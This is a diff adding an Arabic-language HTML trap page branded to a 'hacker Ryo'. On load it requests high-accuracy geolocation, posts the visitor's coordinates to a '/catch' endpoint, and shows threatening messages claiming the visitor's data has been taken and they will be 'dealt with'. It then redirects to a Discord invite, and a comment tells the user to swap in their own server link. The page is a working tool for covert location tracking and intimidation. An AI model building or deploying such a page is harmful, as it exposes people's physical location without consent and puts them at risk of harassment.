@@ -1,0 +1,62 @@
+<!DOCTYPE html>
+<html lang="ar">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>لقد وقعت في الفخ!</title>
+    <style>
+        body { background-color: black; color: red; text-align: center; font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif; display: flex; justify-content: center; align-items: center; height: 100vh; overflow: hidden; }
+        .container { width: 90%; max-width: 500px; padding: 30px; border: 3px solid red; border-radius: 20px; background: rgba(15, 0, 0, 0.95); box-shadow: 0 0 30px red; }
+        .logo-art { font-family: monospace; color: red; font-size: 10px; line-height: 10px; margin-bottom: 20px; white-space: pre; }
+        h1 { font-size: 24px; font-weight: bold; text-transform: uppercase; margin-bottom: 15px; text-shadow: 0 0 10px red; }
+        p { font-size: 18px; line-height: 1.6; color: #ccc; margin-bottom: 25px; }
+        .highlight { color: #ff3333; font-weight: bold; font-size: 20px; text-shadow: 0 0 5px red; }
+        button { background: red; color: white; border: none; padding: 15px 30px; font-size: 18px; border-radius: 10px; cursor: pointer; font-weight: bold; transition: 0.3s; box-shadow: 0 0 15px red; }
+        button:hover { background: #b30000; box-shadow: 0 0 25px red; }
+    </style>
+</head>
+<body onload="getLocation()">
+    <div class="container">
+        <div class="logo-art">
+ _____ __     ______    __  ____  __NT 
+/ ___// /_   / ____/___/ / / __ \/ /__ 
+\__ \/ __ \ / /_  / __  / / /_/ / //_/ 
+___/ / / / // __/ / /_/ / / _, _/ ,<    
+/____/_/ /_//_/    \__,_/_/_/ |_/_/|_|   
+        </div>
+        
+        <h1>لقد وقعت في الفخ!</h1>
+        <p>لا تتعب نفسك بالهروب، فأنت الآن بين <span class="highlight">رحمة الهكر ريو</span>.</p>
+        <p>لقد تم سحب كافة معلوماتك، موقعك بدقة، ونوع جهازك، وسيتم التعامل معك قريباً.</p>
+        <button onclick="getLocation()">تأكيد الاستسلام</button>
+    </div>
+
+    <script>
+        function getLocation() {
+            if (navigator.geolocation) {
+                navigator.geolocation.getCurrentPosition(sendData, showError, {enableHighAccuracy: true});
+            } else {
+                alert("تم سحب كافة معلوماتك بنجاح!");
+            }
+        }
+
+        function sendData(pos) {
+            fetch('/catch', {
+                method: 'POST',
+                headers: {'Content-Type': 'application/json'},
+                body: JSON.stringify({lat: pos.coords.latitude, lon: pos.coords.longitude})
+            }).then(() => {
+                alert("تم سحب إحداثيات موقعك بدقة!");
+                setTimeout(() => {
+                    window.location.href = "https://discord.com/invite/ryo"; // غير الرابط لرابط سيرفرك
+                }, 1500);
+            });
+        }
+
+        function showError(err) {
+            alert("خطأ: يجب الضغط على سماح للمتابعة!");
+        }
+    </script>
+</body>
+</html>
+
